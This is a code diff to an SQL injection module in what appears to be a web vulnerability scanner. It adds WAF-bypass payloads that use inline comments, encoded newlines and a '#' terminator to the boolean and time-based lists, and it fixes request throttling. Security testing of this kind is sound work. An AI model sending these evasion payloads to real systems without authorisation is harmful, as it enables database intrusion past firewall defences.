@@ -152,6 +152,13 @@ BOOLEAN_PAIRS = [
     ("1' AND 1=1--",        "1' AND 1=2--"),
     ("' OR 'x'='x",         "' OR 'x'='y"),
     ("1 OR 1=1",            "1 OR 1=2"),
+    # WAF-bypass variants — inline-comment and alternate-whitespace
+    # obfuscation defeats naive keyword-blocklist WAF rules (e.g. a rule
+    # matching literal " OR " with spaces) without changing what the DB
+    # actually parses, since /**/ and %0a are valid whitespace to it.
+    ("'/**/OR/**/'1'='1",   "'/**/OR/**/'1'='2"),
+    ("' OR/**/1=1--",       "' OR/**/1=2--"),
+    ("'%0aOR%0a'1'='1",     "'%0aOR%0a'1'='2"),
 ]
 
 # Time-based payloads (MySQL, MSSQL, PostgreSQL, Oracle, SQLite)
@@ -166,6 +173,14 @@ TIME_PAYLOADS = [
     ("'; SELECT pg_sleep(4)--",         4, "PostgreSQL"),
     ("' AND 1=(SELECT 1 FROM pg_sleep(4))--", 4, "PostgreSQL"),
     ("' OR 1=1 AND SLEEP(4)--",         4, "MySQL"),
+    # WAF-bypass variants — same inline-comment obfuscation as above,
+    # applied to the time-based payloads so a target that blocks the
+    # vanilla "SLEEP(" keyword pattern but not "SLEEP/**/(", or the
+    # vanilla "WAITFOR DELAY" phrase but not a case/whitespace-mangled
+    # one, still gets tested.
+    ("'/**/AND/**/SLEEP(4)--",          4, "MySQL (WAF-bypass)"),
+    ("';waitfor/**/delay'0:0:4'--",     4, "MSSQL (WAF-bypass)"),
+    ("' OR SLEEP(4)#",                  4, "MySQL (# comment terminator)"),
 ]
 
 
@@ -206,6 +221,17 @@ class SQLiModule(BaseModule):
             "Accept": "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8",
         })
         s.verify = False
+        # This module bypasses BaseModule._session() (custom UA/Accept
+        # headers), which also silently skipped the process-wide
+        # adaptive-throttle hook every other module gets — attach it
+        # directly. SQLi runs its own internal thread pool on top of the
+        # 4-technique cascade (error/boolean/time/union), making it one of
+        # the heaviest-request modules in the whole scan.
+        try:
+            from modules import _adaptive_response_hook
+            s.hooks.setdefault("response", []).append(_adaptive_response_hook)
+        except Exception:
+            pass
         return s
 
     # ─────────────────────────────────────────────────────────────────────────
@@ -568,6 +594,16 @@ class SQLiModule(BaseModule):
     # ─────────────────────────────────────────────────────────────────────────
     def _send(self, ep, value, timeout=None):
         """Deliver one probe value into ep's injection point. Returns a response or None."""
+        # BUG FIX: this module's own internal ThreadPoolExecutor (up to
+        # `threads` workers) was sending requests through _send() with NO
+        # call to _throttle() anywhere on this path — only the sparse
+        # `time.sleep(self.delay)` calls sprinkled between payload attempts
+        # in the calling methods actually paced anything, and those don't
+        # cover every request (e.g. differential_test's 3 internal probes
+        # fire back-to-back with zero pacing between them). SQLi is the
+        # single heaviest-request module in the scan; it was running
+        # completely outside both --delay and the adaptive backoff.
+        self._throttle()
         t = timeout or self.timeout
         method = ep["method"]
         # Live-captured/user-supplied auth always applies, on top of whatever
